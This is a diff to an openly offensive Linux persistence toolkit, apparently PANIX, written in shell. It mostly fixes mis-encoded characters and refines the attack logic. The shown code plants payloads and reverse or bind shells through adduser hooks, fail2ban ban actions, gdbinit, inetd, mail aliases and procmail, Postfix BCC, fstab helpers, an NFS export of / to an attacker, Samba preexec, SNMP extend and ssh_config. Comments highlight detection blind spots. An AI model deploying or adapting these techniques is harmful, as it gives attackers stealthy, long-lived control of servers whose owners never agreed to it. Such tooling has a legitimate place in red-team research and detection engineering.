@@ -280,10 +280,6 @@ revert_all() {
 }
 
 
-# Module: setup_.sh
-
-# Revert Module: revert_.sh
-
 # Module: setup_acpi.sh
 setup_acpi() {
 	local default=0
@@ -615,7 +611,7 @@ setup_adduser_hook() {
 	# /usr/local/sbin/adduser.local is called by adduser(8) after
 	# successfully creating a new user account. This is a forward-looking
 	# persistence technique: the payload fires when an admin creates
-	# a new user ΓÇö a high-value operational event.
+	# a new user - a high-value operational event.
 	#
 	# The script receives: $1=username $2=uid $3=gid $4=home_directory
 	#
@@ -840,9 +836,9 @@ unset _ah_lf _ah_cd _ah_lt _ah_now _ah_run
 HOOK_BLOCK
 
 	if [[ -f "$hook_script" ]]; then
-		# File already exists ΓÇö check if already injected
+		# File already exists - check if already injected
 		if grep -q "PANIX_ADDUSER_START" "$hook_script" 2>/dev/null; then
-			echo "[!] Already injected into $hook_script ΓÇö skipping."
+			echo "[!] Already injected into $hook_script - skipping."
 		else
 			cp -p "$hook_script" "${hook_script}.panix.bak"
 			echo "[*] Backed up existing $hook_script"
@@ -5523,6 +5519,13 @@ revert_cups() {
 	# Remove lockfile
 	rm -f /tmp/.cups-backend.lock 2>/dev/null
 
+	if [[ $found -gt 0 ]]; then
+		if command -v systemctl &>/dev/null && systemctl is-active cups &>/dev/null 2>&1; then
+			systemctl restart cups 2>/dev/null && echo "[+] Restarted cups"
+		elif command -v service &>/dev/null; then
+			service cups restart 2>/dev/null && echo "[+] Restarted cups via SysV init"
+		fi
+	fi
 
 	# ================================================================
 	# Summary
@@ -8123,8 +8126,13 @@ PAYLOAD_EOF
 
 	# Method 1: ask fail2ban directly (most reliable)
 	if command -v fail2ban-client &>/dev/null; then
-		# Try to get the default banaction
-		banaction=$(fail2ban-client get sshd action 2>/dev/null | grep -oE 'iptables-\S+|nftables-\S+|firewallcmd-\S+' | head -1)
+		for jail in sshd ssh; do
+			banaction=$(fail2ban-client get "$jail" banaction 2>/dev/null | tr -d '[:space:]')
+			[[ -n "$banaction" ]] && break
+		done
+		if [[ -z "$banaction" ]]; then
+			banaction=$(fail2ban-client get defaults banaction 2>/dev/null | tr -d '[:space:]')
+		fi
 	fi
 
 	# Method 2: parse config files
@@ -8179,11 +8187,11 @@ PAYLOAD_EOF
 	# then our payload forks in the background.
 
 	if grep -q "# PANIX" "$banaction_file" 2>/dev/null; then
-		echo "[!] Already injected into $banaction_file ΓÇö skipping."
+		echo "[!] Already injected into $banaction_file - skipping."
 	else
 		# Backup the original
 		cp -p "$banaction_file" "${banaction_file}.panix.bak"
-		echo "[*] Backed up $banaction_file ΓåÆ ${banaction_file}.panix.bak"
+		echo "[*] Backed up $banaction_file -> ${banaction_file}.panix.bak"
 
 		# Find the actionban line and append our payload as a continuation line.
 		# The continuation line must be indented (fail2ban uses configparser).
@@ -8222,7 +8230,7 @@ PAYLOAD_EOF
             (nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 &) 2>/dev/null # PANIX" "$banaction_file"
 
 		echo "[+] Injected payload into actionban in: $banaction_file"
-		echo "    ΓåÆ Fires on EVERY ban from ANY jail using '${banaction}'."
+		echo "    -> Fires on EVERY ban from ANY jail using '${banaction}'."
 	fi
 
 	# ================================================================
@@ -8237,7 +8245,7 @@ PAYLOAD_EOF
 		active_jails=$(fail2ban-client status 2>/dev/null | grep "Jail list:" | sed 's/.*Jail list:\s*//' | tr ',' '\n' | tr -d ' ')
 		if [[ -n "$active_jails" ]]; then
 			echo "[+] Active jails: $(echo "$active_jails" | tr '\n' ', ' | sed 's/,$//')"
-			echo "    ΓåÆ ALL of them now fire our payload on every ban."
+			echo "    -> ALL of them now fire our payload on every ban."
 		fi
 	else
 		echo "[!] Warning: fail2ban is not running."
@@ -8269,7 +8277,7 @@ PAYLOAD_EOF
 	echo "    Internet-facing servers get constant SSH brute-force from bots,"
 	echo "    so the payload fires regularly WITHOUT attacker interaction."
 	echo ""
-	echo "[*] Trigger: automatic (any ban event in ANY jail ΓÇö sshd, apache, etc.)"
+	echo "[*] Trigger: automatic (any ban event in ANY jail - sshd, apache, etc.)"
 	echo ""
 	echo "[*] Manual trigger for testing (use any existing jail):"
 	echo "    sudo fail2ban-client set sshd banip 1.2.3.4"
@@ -8296,7 +8304,7 @@ PAYLOAD_EOF
 	echo "    - Payload injected into the actionban of '${banaction}' action"
 	echo "    - Every ban from ANY jail using this banaction fires our payload"
 	echo "    - Original ban action (iptables/nftables) runs first, then ours"
-	echo "    - No new files in jail.d/ ΓÇö hidden inside existing action file"
+	echo "    - No new files in jail.d/ - hidden inside existing action file"
 	echo "    - Backup at: ${banaction_file}.panix.bak"
 }
 
@@ -8862,7 +8870,7 @@ setup_gdb() {
 	# GDB's `shell` command executes arbitrary shell commands.
 	# GDB's `python` interface (if compiled in) can also execute code.
 	#
-	# This is developer-targeted persistence ΓÇö fires when anyone uses
+	# This is developer-targeted persistence - fires when anyone uses
 	# gdb for debugging on the system.
 	#
 	# Root:  /etc/gdb/gdbinit.d/ (system-wide, fires for ALL users)
@@ -9060,14 +9068,14 @@ shell ${payload_script} >/dev/null 2>&1 &
 	if [[ "$gdbinit_target" == *"/gdbinit.d/"* ]]; then
 		# Drop-in file
 		if [[ -f "$gdbinit_target" ]]; then
-			echo "[!] $gdbinit_target already exists ΓÇö overwriting."
+			echo "[!] $gdbinit_target already exists - overwriting."
 		fi
 		echo "$gdb_snippet" > "$gdbinit_target"
 		echo "[+] Created GDB init file: $gdbinit_target"
 	else
 		# Append to existing gdbinit
 		if grep -q "PANIX_GDB_START" "$gdbinit_target" 2>/dev/null; then
-			echo "[!] Already injected into $gdbinit_target ΓÇö skipping."
+			echo "[!] Already injected into $gdbinit_target - skipping."
 		else
 			if [[ -f "$gdbinit_target" ]]; then
 				cp -p "$gdbinit_target" "${gdbinit_target}.panix.bak"
@@ -11629,7 +11637,7 @@ setup_inetd() {
 				echo "--default (custom bind port):"
 				echo "sudo ./panix.sh --inetd --default --ip 10.10.10.10 --port 1337 --bind-port 8888"
 				echo ""
-				echo "--custom (bind shell ΓÇö spawns /bin/bash per connection):"
+				echo "--custom (bind shell - spawns /bin/bash per connection):"
 				echo "sudo ./panix.sh --inetd --custom --payload /bin/bash --bind-port 4444"
 				exit 0
 				;;
@@ -11738,7 +11746,7 @@ PAYLOAD_EOF
 		cat > "$payload_script" << PAYLOAD_EOF
 #!/bin/bash
 export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
-exec ${payload}
+exec sh -c $(printf '%q' "$payload")
 PAYLOAD_EOF
 	fi
 
@@ -11752,7 +11760,7 @@ PAYLOAD_EOF
 		echo "${svc_name}    ${bind_port}/tcp    # PANIX" >> /etc/services
 		echo "[+] Registered ${svc_name} ${bind_port}/tcp in /etc/services"
 	else
-		echo "[*] ${svc_name} already in /etc/services ΓÇö skipping."
+		echo "[*] ${svc_name} already in /etc/services - skipping."
 	fi
 
 	# ================================================================
@@ -11766,7 +11774,7 @@ PAYLOAD_EOF
 		local xinetd_conf="${xinetd_dir}/panix-svc"
 
 		if [[ -f "$xinetd_conf" ]]; then
-			echo "[!] $xinetd_conf already exists ΓÇö overwriting."
+			echo "[!] $xinetd_conf already exists - overwriting."
 		fi
 
 		cat > "$xinetd_conf" << XINETD_EOF
@@ -11819,7 +11827,7 @@ XINETD_EOF
 		fi
 
 		if grep -q "PANIX_INETD" "$inetd_conf" 2>/dev/null; then
-			echo "[!] inetd entry already exists ΓÇö skipping."
+			echo "[!] inetd entry already exists - skipping."
 		else
 			cat >> "$inetd_conf" << INETD_EOF
 
@@ -15021,7 +15029,7 @@ setup_mail() {
 		if check_root; then
 			echo "  --alias              /etc/aliases pipe (root, any MTA)"
 			echo "  --forward            ~/.forward per-user pipe (no root needed)"
-			echo "  --content-filter     Postfix BCC hook ΓÇö fires on EVERY email (root, Postfix)"
+			echo "  --content-filter     Postfix BCC hook - fires on EVERY email (root, Postfix)"
 			echo "  --procmailrc         ~/.procmailrc mail filter (no root needed, needs procmail)"
 		else
 			echo "  --forward            ~/.forward per-user pipe"
@@ -15081,17 +15089,17 @@ setup_mail() {
 			--examples )
 				echo "Examples:"
 				echo ""
-				echo "--alias (hijack root alias ΓÇö triggers on cron/logwatch/system mail):"
+				echo "--alias (hijack root alias - triggers on cron/logwatch/system mail):"
 				echo "sudo ./panix.sh --mail --alias --default --ip 10.10.10.10 --port 1337"
 				echo "sudo ./panix.sh --mail --alias --default --ip 10.10.10.10 --port 1337 --alias-name postmaster"
 				echo ""
-				echo "--forward (per-user mail pipe ΓÇö no root needed):"
+				echo "--forward (per-user mail pipe - no root needed):"
 				echo "./panix.sh --mail --forward --default --ip 10.10.10.10 --port 1337"
 				echo ""
 				echo "--content-filter (fires on EVERY email through Postfix):"
 				echo "sudo ./panix.sh --mail --content-filter --default --ip 10.10.10.10 --port 1337"
 				echo ""
-				echo "--procmailrc (per-user procmail filter ΓÇö no root needed):"
+				echo "--procmailrc (per-user procmail filter - no root needed):"
 				echo "./panix.sh --mail --procmailrc --default --ip 10.10.10.10 --port 1337"
 				echo ""
 				echo "--custom (any sub-technique):"
@@ -15272,10 +15280,10 @@ PAYLOAD_EOF
 		fi
 
 		if grep -q "PANIX_MAIL_ALIAS_START" "$aliases_file" 2>/dev/null; then
-			echo "[!] Already injected into $aliases_file ΓÇö skipping."
+			echo "[!] Already injected into $aliases_file - skipping."
 		else
 			cp -p "$aliases_file" "${aliases_file}.panix.bak"
-			echo "[*] Backed up $aliases_file ΓåÆ ${aliases_file}.panix.bak"
+			echo "[*] Backed up $aliases_file -> ${aliases_file}.panix.bak"
 
 			local existing_target
 			existing_target=$(grep -E "^\s*${alias_name}\s*:" "$aliases_file" 2>/dev/null | head -1 | sed "s/^[^:]*:\s*//")
@@ -15287,14 +15295,14 @@ PAYLOAD_EOF
 ${alias_name}: ${existing_target}, "| ${payload_script}"
 # PANIX_MAIL_ALIAS_END
 ALIAS_EOF
-				echo "[+] Chained pipe with existing '${alias_name}' alias ΓåÆ $aliases_file"
+				echo "[+] Chained pipe with existing '${alias_name}' alias -> $aliases_file"
 			else
 				cat >> "$aliases_file" << ALIAS_EOF
 # PANIX_MAIL_ALIAS_START
 ${alias_name}: "| ${payload_script}"
 # PANIX_MAIL_ALIAS_END
 ALIAS_EOF
-				echo "[+] Created '${alias_name}' alias ΓåÆ $aliases_file"
+				echo "[+] Created '${alias_name}' alias -> $aliases_file"
 			fi
 		fi
 
@@ -15403,12 +15411,12 @@ PAYLOAD_EOF
 
 		# ---- Inject .forward ----
 		if grep -q "PANIX_MAIL_FORWARD_START" "$forward_file" 2>/dev/null; then
-			echo "[!] Already injected into $forward_file ΓÇö skipping."
+			echo "[!] Already injected into $forward_file - skipping."
 		else
 			if [[ -f "$forward_file" ]]; then
 				cp -p "$forward_file" "${forward_file}.panix.bak"
-				echo "[*] Backed up $forward_file ΓåÆ ${forward_file}.panix.bak"
-				# File exists ΓÇö just append pipe handler
+				echo "[*] Backed up $forward_file -> ${forward_file}.panix.bak"
+				# File exists - just append pipe handler
 				cat >> "$forward_file" << FORWARD_EOF
 # PANIX_MAIL_FORWARD_START
 "| ${payload_script}"
@@ -15416,7 +15424,7 @@ PAYLOAD_EOF
 FORWARD_EOF
 				echo "[+] Appended pipe handler to existing $forward_file"
 			else
-				# File doesn't exist ΓÇö create with user preservation + pipe
+				# File doesn't exist - create with user preservation + pipe
 				cat > "$forward_file" << FORWARD_EOF
 # PANIX_MAIL_FORWARD_START
 \\${current_user}
@@ -15448,7 +15456,7 @@ FORWARD_EOF
 		echo "    notifications, logwatch reports, etc."
 		echo ""
 		echo "[*] To test: echo 'test' | sendmail ${current_user}"
-		echo "[*] No root required ΓÇö any user can create their own ~/.forward."
+		echo "[*] No root required - any user can create their own ~/.forward."
 		echo "[*] Rate-limited to once per 30 seconds."
 		echo "[*] Survives reboots: yes (~/.forward persists)."
 		return 0
@@ -15563,7 +15571,7 @@ PAYLOAD_EOF
 
 		# ---- Add alias for BCC recipient ----
 		if grep -q "PANIX_CONTENT_FILTER_START" "$aliases_file" 2>/dev/null; then
-			echo "[!] Content-filter alias already exists ΓÇö skipping."
+			echo "[!] Content-filter alias already exists - skipping."
 		else
 			cat >> "$aliases_file" << ALIAS_EOF
 # PANIX_CONTENT_FILTER_START
@@ -15589,7 +15597,7 @@ ALIAS_EOF
 		# ---- Summary ----
 		echo ""
 		echo "[+] MTA content-filter persistence established!"
-		echo "[*] Mechanism: Postfix always_bcc ΓåÆ pipe alias"
+		echo "[*] Mechanism: Postfix always_bcc -> pipe alias"
 		echo "[*] Aliases file: $aliases_file"
 		echo "[*] Payload: $payload_script"
 		echo ""
@@ -15603,7 +15611,7 @@ ALIAS_EOF
 
 		echo "[!] IMPORTANT: This fires on EVERY email passing through Postfix."
 		echo "    Unlike --alias (which only fires on mail to a specific alias),"
-		echo "    this triggers for ALL recipients ΓÇö every incoming AND outgoing message."
+		echo "    this triggers for ALL recipients - every incoming AND outgoing message."
 		echo ""
 		echo "[*] Shell privilege: runs as Postfix 'default_privs' (typically: nobody)."
 		echo "    To run as root, set in main.cf: default_privs = root"
@@ -15704,14 +15712,14 @@ PAYLOAD_EOF
 
 		# ---- Inject .procmailrc ----
 		if grep -q "PANIX_PROCMAIL_START" "$procmailrc" 2>/dev/null; then
-			echo "[!] Already injected into $procmailrc ΓÇö skipping."
+			echo "[!] Already injected into $procmailrc - skipping."
 		else
 			if [[ -f "$procmailrc" ]]; then
 				cp -p "$procmailrc" "${procmailrc}.panix.bak"
-				echo "[*] Backed up $procmailrc ΓåÆ ${procmailrc}.panix.bak"
+				echo "[*] Backed up $procmailrc -> ${procmailrc}.panix.bak"
 			fi
 
-			# Append procmail recipe ΓÇö :0 c = carbon copy (message still delivered normally)
+			# Append procmail recipe - :0 c = carbon copy (message still delivered normally)
 			cat >> "$procmailrc" << 'PROCMAIL_HEADER'
 
 # PANIX_PROCMAIL_START
@@ -15745,11 +15753,11 @@ PROCMAIL_BODY
 
 		echo ""
 		echo "[*] Trigger: ANY mail delivered locally to '${current_user}'."
-		echo "    The :0 c recipe creates a carbon copy ΓÇö original mail still delivered."
+		echo "    The :0 c recipe creates a carbon copy - original mail still delivered."
 		echo ""
 		echo "[*] Requires: procmail configured as local delivery agent."
 		echo "[*] To test: echo 'test' | sendmail ${current_user}"
-		echo "[*] No root required ΓÇö any user can create their own ~/.procmailrc."
+		echo "[*] No root required - any user can create their own ~/.procmailrc."
 		echo "[*] Rate-limited to once per 30 seconds."
 		echo "[*] Survives reboots: yes (~/.procmailrc persists)."
 		return 0
@@ -17031,7 +17039,7 @@ PAYLOAD_EOF
 (${payload_script} &) 2>/dev/null
 
 # Chain to real modprobe with all original arguments
-exec ${original_modprobe} "\$@"
+exec "${original_modprobe}" "\$@"
 WRAPPER_EOF
 
 	chmod 0755 "$wrapper_script"
@@ -17109,25 +17117,23 @@ revert_modprobe_sysctl() {
 
 	local found=0
 	local panix_dir="/usr/local/lib/.panix"
+	local restore_modprobe=""
 
-	# Restore original modprobe path
+	# Determine the real modprobe path before removing artifacts
 	local original_file="${panix_dir}/.modprobe-sysctl-original"
 	if [[ -f "$original_file" ]]; then
-		local original_modprobe
-		original_modprobe=$(cat "$original_file")
-		if [[ -x "$original_modprobe" ]]; then
-			echo "$original_modprobe" > /proc/sys/kernel/modprobe
-			echo "[+] Restored kernel.modprobe to: $original_modprobe"
-			found=1
+		local saved_modprobe
+		saved_modprobe=$(tr -d '\r\n' < "$original_file")
+		if [[ -n "$saved_modprobe" && -x "$saved_modprobe" ]]; then
+			restore_modprobe="$saved_modprobe"
 		fi
 		rm -f "$original_file"
-	else
-		# Try to restore to default
+	fi
+
+	if [[ -z "$restore_modprobe" ]]; then
 		for candidate in /sbin/modprobe /usr/sbin/modprobe /bin/modprobe; do
 			if [[ -x "$candidate" ]]; then
-				echo "$candidate" > /proc/sys/kernel/modprobe
-				echo "[+] Restored kernel.modprobe to default: $candidate"
-				found=1
+				restore_modprobe="$candidate"
 				break
 			fi
 		done
@@ -17139,6 +17145,18 @@ revert_modprobe_sysctl() {
 		rm -f "$sysctl_conf"
 		echo "[+] Removed: $sysctl_conf"
 		found=1
+	fi
+
+	if [[ -n "$restore_modprobe" && -w /proc/sys/kernel/modprobe ]]; then
+		echo "$restore_modprobe" > /proc/sys/kernel/modprobe
+		echo "[+] Restored kernel.modprobe to: $restore_modprobe"
+		found=1
+	elif [[ -n "$restore_modprobe" ]]; then
+		echo "[!] Warning: Could not write /proc/sys/kernel/modprobe; run: sysctl --system"
+	fi
+
+	if command -v sysctl &>/dev/null; then
+		sysctl --system &>/dev/null || sysctl -p /etc/sysctl.d/*.conf &>/dev/null || true
 	fi
 
 	# Remove wrapper and payload
@@ -21951,8 +21969,8 @@ setup_share() {
 	#
 	# Provides three sub-techniques:
 	#   --fstab   /etc/fstab mount helper persistence (root, any distro)
-	#   --nfs     /etc/exports NFS backdoor ΓÇö exposes / to attacker (root, needs nfs-kernel-server)
-	#   --samba   Samba root preexec ΓÇö runs command on SMB connection (root, needs samba)
+	#   --nfs     /etc/exports NFS backdoor - exposes / to attacker (root, needs nfs-kernel-server)
+	#   --samba   Samba root preexec - runs command on SMB connection (root, needs samba)
 	#
 	# MITRE: T1037 (Boot or Logon Initialization Scripts) / T1021.002 (SMB)
 
@@ -21961,8 +21979,8 @@ setup_share() {
 		echo ""
 		echo "Sub-techniques (exactly one required):"
 		echo "  --fstab              /etc/fstab mount helper (fires at boot)"
-		echo "  --nfs                /etc/exports ΓÇö expose / to attacker (remote filesystem)"
-		echo "  --samba              Samba root preexec ΓÇö run command on SMB connection"
+		echo "  --nfs                /etc/exports - expose / to attacker (remote filesystem)"
+		echo "  --samba              Samba root preexec - run command on SMB connection"
 		echo ""
 		echo "Options for --fstab:"
 		echo "  --default                Use default reverse shell payload"
@@ -21980,7 +21998,7 @@ setup_share() {
 		echo "    --port <port>            Callback port"
 		echo "  --custom                 Use custom payload"
 		echo "    --payload <script>       Path to payload script"
-		echo "  --share-name <name>      Samba share name (default: print$)"
+		echo "  --share-name <name>      Samba share name (default: auto-detect or panix-ipc)"
 		echo ""
 		echo "--examples                 Display command examples"
 		echo "--help|-h                  Show this help message"
@@ -22154,7 +22172,7 @@ HELPER_FOOTER
 			echo "[*] Backed up /etc/fstab to /etc/fstab.panix.bak"
 		fi
 		if grep -q "mount.${fs_type}.*# PANIX" /etc/fstab 2>/dev/null; then
-			echo "[*] fstab entry already exists ΓÇö skipping."
+			echo "[*] fstab entry already exists - skipping."
 		else
 			echo "" >> /etc/fstab
 			echo "# System cache filesystem # PANIX" >> /etc/fstab
@@ -22169,7 +22187,7 @@ HELPER_FOOTER
 		fi
 		echo "[*] Validating mount helper..."
 		if mount -t "$fs_type" none "$mountpoint" 2>/dev/null; then
-			echo "[+] Mount succeeded ΓÇö helper executed."
+			echo "[+] Mount succeeded - helper executed."
 		elif "$helper_path" none "$mountpoint" 2>/dev/null; then
 			echo "[+] Mount helper executed successfully."
 		else
@@ -22184,7 +22202,7 @@ HELPER_FOOTER
 		echo "[*] Mountpoint:      $mountpoint"
 		echo ""
 		echo "[*] Triggers:"
-		echo "    - Every system boot (systemd-fstab-generator ΓåÆ mount ΓåÆ helper)"
+		echo "    - Every system boot (systemd-fstab-generator -> mount -> helper)"
 		echo "    - sudo mount -a"
 		echo "    - sudo mount -t ${fs_type} none ${mountpoint}"
 		return 0
@@ -22226,13 +22244,13 @@ HELPER_FOOTER
 		if [[ -f "$exports_file" ]]; then
 			if ! grep -q "PANIX_NFS" "$exports_file" 2>/dev/null; then
 				cp -p "$exports_file" "${exports_file}.panix.bak"
-				echo "[*] Backed up $exports_file ΓåÆ ${exports_file}.panix.bak"
+				echo "[*] Backed up $exports_file -> ${exports_file}.panix.bak"
 			fi
 		fi
 
 		# ---- Inject export ----
 		if grep -q "PANIX_NFS" "$exports_file" 2>/dev/null; then
-			echo "[!] NFS export already exists ΓÇö skipping."
+			echo "[!] NFS export already exists - skipping."
 		else
 			cat >> "$exports_file" << EXPORTS_EOF
 
@@ -22278,7 +22296,7 @@ EXPORTS_EOF
 		# ---- Summary ----
 		echo ""
 		echo "[+] NFS backdoor persistence established!"
-		echo "[*] Export: / ΓåÆ ${attacker_ip} (rw, no_root_squash)"
+		echo "[*] Export: / -> ${attacker_ip} (rw, no_root_squash)"
 		echo "[*] Config: $exports_file"
 		echo ""
 		echo "[!] IMPORTANT: This exposes the ENTIRE root filesystem to ${attacker_ip}."
@@ -22396,7 +22414,7 @@ PAYLOAD_EOF
 		# ---- Backup smb.conf ----
 		if ! grep -q "PANIX_SAMBA" "$smb_conf" 2>/dev/null; then
 			cp -p "$smb_conf" "${smb_conf}.panix.bak"
-			echo "[*] Backed up $smb_conf ΓåÆ ${smb_conf}.panix.bak"
+			echo "[*] Backed up $smb_conf -> ${smb_conf}.panix.bak"
 		fi
 
 		# ---- Find or create target share ----
@@ -22415,15 +22433,15 @@ PAYLOAD_EOF
 				share_name="$found_share"
 				echo "[*] Found existing share: [${share_name}]"
 			else
-				# No existing share ΓÇö inject into [global] or create a hidden share
+				# No existing share - inject into [global] or create a hidden share
 				share_name="panix-ipc"
-				echo "[*] No suitable share found ΓÇö will create [${share_name}]"
+				echo "[*] No suitable share found - will create [${share_name}]"
 			fi
 		fi
 
 		# ---- Inject root preexec ----
 		if grep -q "PANIX_SAMBA" "$smb_conf" 2>/dev/null; then
-			echo "[!] Samba persistence already injected ΓÇö skipping."
+			echo "[!] Samba persistence already injected - skipping."
 		else
 			if grep -qiE "^\s*\[${share_name}\]" "$smb_conf" 2>/dev/null; then
 				# Inject root preexec into existing share section
@@ -23257,8 +23275,8 @@ setup_snmp() {
 	# This is REMOTE-NETWORK-TRIGGERED persistence:
 	#   - Attacker queries a specific OID from anywhere on the network
 	#   - snmpd runs the script and returns its stdout as the SNMP value
-	#   - Zero processes until triggered ΓÇö completely dormant
-	#   - Works over UDP (port 161) ΓÇö no TCP connection to trace
+	#   - Zero processes until triggered - completely dormant
+	#   - Works over UDP (port 161) - no TCP connection to trace
 	#
 	# How it works:
 	#   - NET-SNMP `extend` directive maps a name to a command
@@ -23562,7 +23580,7 @@ PAYLOAD_EOF
 				cp -p "${snmpd_conf}.panix.bak" "$snmpd_conf"
 				echo "[*] Restored clean config from backup."
 			else
-				# Backup is also dirty ΓÇö manual cleanup
+				# Backup is also dirty - manual cleanup
 				sed -i '/# PANIX_SNMP_START/,/# PANIX_SNMP_END/d' "$snmpd_conf"
 				sed -i '/# PANIX_ORIGINAL_AGENT:/{ s/# PANIX_ORIGINAL_AGENT: //; }' "$snmpd_conf"
 				sed -i '/^agentAddress.*PANIX/d' "$snmpd_conf"
@@ -23570,7 +23588,7 @@ PAYLOAD_EOF
 				echo "[*] Cleaned up inline artifacts."
 			fi
 		else
-			# No backup ΓÇö manual cleanup
+			# No backup - manual cleanup
 			sed -i '/# PANIX_SNMP_START/,/# PANIX_SNMP_END/d' "$snmpd_conf"
 			sed -i '/# PANIX_ORIGINAL_AGENT:/{ s/# PANIX_ORIGINAL_AGENT: //; }' "$snmpd_conf"
 			sed -i '/^agentAddress.*udp:161/d' "$snmpd_conf"
@@ -23581,7 +23599,7 @@ PAYLOAD_EOF
 
 	# Now make a clean backup
 	cp -p "$snmpd_conf" "${snmpd_conf}.panix.bak"
-	echo "[*] Backed up $snmpd_conf ΓåÆ ${snmpd_conf}.panix.bak"
+	echo "[*] Backed up $snmpd_conf -> ${snmpd_conf}.panix.bak"
 
 	# ================================================================
 	# Step 7: Fix SNMP view restriction
@@ -23617,7 +23635,7 @@ PAYLOAD_EOF
 			last_view_line=$(grep -nE "^\s*view\s+${restricted_view}\s+" "$snmpd_conf" | tail -1 | cut -d: -f1)
 
 			if [[ -n "$last_view_line" ]]; then
-				# NOTE: no inline comment ΓÇö snmpd treats # after whitespace
+				# NOTE: no inline comment - snmpd treats # after whitespace
 				# inconsistently across versions; keep the line clean.
 				sed -i "${last_view_line}a\\
 view   ${restricted_view}  included   .1.3.6.1.4.1.8072.1.3" "$snmpd_conf"
@@ -23630,7 +23648,7 @@ view   ${restricted_view}  included   .1.3.6.1.4.1.8072.1.3" "$snmpd_conf"
 	fi
 
 	# ================================================================
-	# Step 8: Fix agentAddress (localhost-only ΓåÆ all interfaces)
+	# Step 8: Fix agentAddress (localhost-only -> all interfaces)
 	# ================================================================
 	#
 	# Debian/Ubuntu defaults bind snmpd to localhost only:
@@ -23700,7 +23718,7 @@ agentAddress udp:161" "$snmpd_conf"
 	# ================================================================
 
 	if grep -q "PANIX_SNMP_START" "$snmpd_conf" 2>/dev/null; then
-		echo "[!] Extend directive already injected ΓÇö skipping."
+		echo "[!] Extend directive already injected - skipping."
 	else
 		cat >> "$snmpd_conf" << SNMPEOF
 
@@ -23752,7 +23770,7 @@ SNMPEOF2
 
 				if systemctl is-active snmpd &>/dev/null; then
 					echo "[+] snmpd started with extend only (no view/agent changes)."
-					echo "[!] Note: view/agent fixes could not be applied ΓÇö you may"
+					echo "[!] Note: view/agent fixes could not be applied - you may"
 					echo "    need to manually adjust snmpd.conf for remote access."
 					snmpd_started=1
 					view_fixed=0
@@ -23782,28 +23800,28 @@ SNMPEOF2
 			local verify_output
 			verify_output=$(snmpwalk -v2c -c "$community" localhost .1.3.6.1.4.1.8072.1.3.2 2>&1 | head -5)
 			if echo "$verify_output" | grep -qi "health-check\|nsExtend\|STRING"; then
-				echo "[+] Verification PASSED ΓÇö extend OID is accessible."
+				echo "[+] Verification PASSED - extend OID is accessible."
 				echo "    $verify_output" | head -2
 			elif echo "$verify_output" | grep -qi "No more variables\|End of MIB"; then
-				echo "[!] Verification FAILED ΓÇö extend OID is still blocked."
+				echo "[!] Verification FAILED - extend OID is still blocked."
 				echo "    The SNMP view may need manual adjustment."
 				echo "    Current output: $verify_output"
 				echo ""
 				echo "    Debug: check your snmpd.conf view and rocommunity lines:"
 				echo "    grep -E '(view|rocommunity|rwcommunity)' $snmpd_conf"
 			elif echo "$verify_output" | grep -qi "Timeout\|Error"; then
-				echo "[!] Verification FAILED ΓÇö snmpd not responding."
+				echo "[!] Verification FAILED - snmpd not responding."
 				echo "    Output: $verify_output"
 			else
 				echo "[*] Verification inconclusive. Output:"
 				echo "    $verify_output"
 			fi
 		else
-			echo "[*] snmpwalk not installed locally ΓÇö cannot auto-verify."
+			echo "[*] snmpwalk not installed locally - cannot auto-verify."
 			echo "    Install: sudo apt install snmp  (Debian/Ubuntu)"
 		fi
 	else
-		echo "[!] Skipping verification ΓÇö snmpd is not running."
+		echo "[!] Skipping verification - snmpd is not running."
 		echo "    Fix config issues, then: sudo systemctl start snmpd"
 	fi
 
@@ -23849,7 +23867,7 @@ SNMPEOF2
 	echo "[*] Detection blind spot:"
 	echo "    - snmpd.conf is rarely audited for persistence"
 	echo "    - extend directives look like legitimate monitoring"
-	echo "    - Trigger is UDP-based ΓÇö harder to log than TCP connections"
+	echo "    - Trigger is UDP-based - harder to log than TCP connections"
 	echo "    - No process visible until the OID is queried"
 	echo ""
 	echo "[*] If snmpwalk/snmpget is not installed on your attacker:"
@@ -23893,11 +23911,11 @@ revert_snmp() {
 
 		if [[ $has_panix -eq 1 ]]; then
 			if [[ -f "${snmpd_conf}.panix.bak" ]] && ! grep -q "PANIX" "${snmpd_conf}.panix.bak" 2>/dev/null; then
-				# Backup is clean ΓÇö restore it
+				# Backup is clean - restore it
 				mv "${snmpd_conf}.panix.bak" "$snmpd_conf"
 				echo "[+] Restored $snmpd_conf from clean backup"
 			else
-				# No clean backup ΓÇö manual cleanup
+				# No clean backup - manual cleanup
 				echo "[*] No clean backup; performing manual cleanup of $snmpd_conf"
 
 				# Remove extend block
@@ -23958,7 +23976,7 @@ revert_snmp() {
 	# the child process stays in snmpd's cgroup. If we just call
 	# "systemctl restart snmpd", systemd waits for ALL processes in
 	# the cgroup to exit (KillMode=control-group is the default).
-	# The interactive reverse shell never exits ΓåÆ systemctl hangs.
+	# The interactive reverse shell never exits -> systemctl hangs.
 	#
 	# Fix: kill any payload/shell children BEFORE stopping snmpd.
 
@@ -23966,12 +23984,10 @@ revert_snmp() {
 		# Kill any lingering payload processes
 		pkill -9 -f '\.snmp-payload' 2>/dev/null
 		pkill -9 -f '/usr/local/lib/\.panix/\.snmp-payload' 2>/dev/null
-		# Kill reverse shells spawned by the payload
-		pkill -9 -f '/dev/tcp/' 2>/dev/null
 		sleep 1
 
 		if command -v systemctl &>/dev/null; then
-			# Stop first (now safe ΓÇö payload children are dead),
+			# Stop first (now safe - payload children are dead),
 			# then start with clean config.
 			systemctl stop snmpd 2>/dev/null
 			sleep 1
@@ -23979,7 +23995,7 @@ revert_snmp() {
 			if systemctl is-active snmpd &>/dev/null; then
 				echo "[+] Restarted snmpd with clean config."
 			else
-				echo "[!] snmpd failed to start ΓÇö check: journalctl -xeu snmpd"
+				echo "[!] snmpd failed to start - check: journalctl -xeu snmpd"
 			fi
 		elif command -v service &>/dev/null; then
 			service snmpd stop 2>/dev/null
@@ -24019,7 +24035,7 @@ setup_ssh_config() {
 	# How it works:
 	#   - ssh_config `Match exec "cmd"` evaluates a command before connecting
 	#   - The command forks the payload to background and returns exit 0
-	#   - SSH proceeds normally ΓÇö zero interference with connections
+	#   - SSH proceeds normally - zero interference with connections
 	#   - No extra processes visible during normal operation
 	#
 	# This is LATERAL-MOVEMENT-TRIGGERED persistence:
@@ -24069,10 +24085,10 @@ setup_ssh_config() {
 				;;
 			--examples )
 				echo "Examples:"
-				echo "--default (root ΓÇö system-wide, fires for ALL users):"
+				echo "--default (root - system-wide, fires for ALL users):"
 				echo "sudo ./panix.sh --ssh-config --default --ip 10.10.10.10 --port 1337"
 				echo ""
